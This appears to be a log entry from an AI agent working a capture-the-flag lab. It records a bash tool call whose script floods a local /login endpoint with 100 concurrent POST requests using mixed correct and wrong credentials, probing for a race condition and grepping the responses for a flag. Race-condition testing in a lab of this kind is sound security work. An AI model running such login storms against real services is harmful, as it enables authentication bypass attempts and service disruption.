@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: directly_call_tool
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"directly_call_tool","directly_call_expectations":"~30s, observe status code distribution and any session anomalies","directly_call_identifier":"script_concurrent_login_post","directly_call_tool_name":"bash","directly_call_tool_params":{"command":"#!/bin/bash\n# Concurrent POST login storm for TOCTOU testing\n# Send 100 concurrent login requests to /login with mixed credentials\n\nTARGET=\"http://127.0.0.1:32907\"\nOUTPUT_DIR=\"/tmp/concurrent_login_$(date +%s)\"\nmkdir -p \"$OUTPUT_DIR\"\n\necho \"=== Starting concurrent login storm to $TARGET/login ===\"\necho \"Output directory: $OUTPUT_DIR\"\necho \"\"\n\n# Function to send a single login request\nsend_login() {\n    local id=$1\n    local user=$2\n    local pass=$3\n    local outfile=\"$OUTPUT_DIR/req_${id}.txt\"\n    \n    curl -s -D - -o /dev/null \\\n         -X POST \\\n         -d \"username=${user}\u0026password=${pass}\" \\\n         -H \"Content-Type: application/x-www-form-urlencoded\" \\\n         -H \"User-Agent: Mozilla/5.0\" \\\n         --connect-timeout 5 \\\n         --max-time 10 \\\n         \"$TARGET/login\" \u003e \"$outfile\" 2\u003e/dev/null\n    \n    # Extract status code\n    local status=$(head -1 \"$outfile\" | awk '{print $2}')\n    echo \"$id:$status\"\n}\n\nexport -f send_login\nexport TARGET OUTPUT_DIR\n\n# Generate mixed credentials: 50 correct, 50 wrong\nCREDS=()\nfor i in $(seq 1 50); do\n    CREDS+=(\"test:test\")\n    CREDS+=(\"test:wrong\")\ndone\n\necho \"Sending 100 concurrent login requests (50 correct + 50 wrong credentials)...\"\n\n# Use background processes for true concurrency\nfor i in $(seq 0 99); do\n    idx=$((i % 100))\n    IFS=':' read -r user pass \u003c\u003c\u003c \"${CREDS[$idx]}\"\n    send_login \"$i\" \"$user\" \"$pass\" \u0026\ndone\nwait\n\necho \"\"\necho \"=== Results Summary ===\"\necho \"Status code distribution:\"\nfor f in \"$OUTPUT_DIR\"/req_*.txt; do\n    [ -f \"$f\" ] \u0026\u0026 head -1 \"$f\" | awk '{print $2}'\ndone | sort | uniq -c | sort -rn\n\necho \"\"\necho \"Any non-302 responses (potential anomalies):\"\nfor f in \"$OUTPUT_DIR\"/req_*.txt; do\n    if [ -f \"$f\" ]; then\n        status=$(head -1 \"$f\" | awk '{print $2}')\n        if [ \"$status\" != \"302\" ]; then\n            echo \"File: $f\"\n            cat \"$f\"\n            echo \"---\"\n        fi\n    fi\ndone\n\necho \"\"\necho \"Checking for flag in responses:\"\ngrep -ri \"flag\" \"$OUTPUT_DIR\" 2\u003e/dev/null || echo \"No 'flag' found in responses\"\n\necho \"\"\necho \"Sample response (first correct login):\"\ncat \"$OUTPUT_DIR/req_1.txt\" 2\u003e/dev/null | head -30","timeout":60}}
+```
+
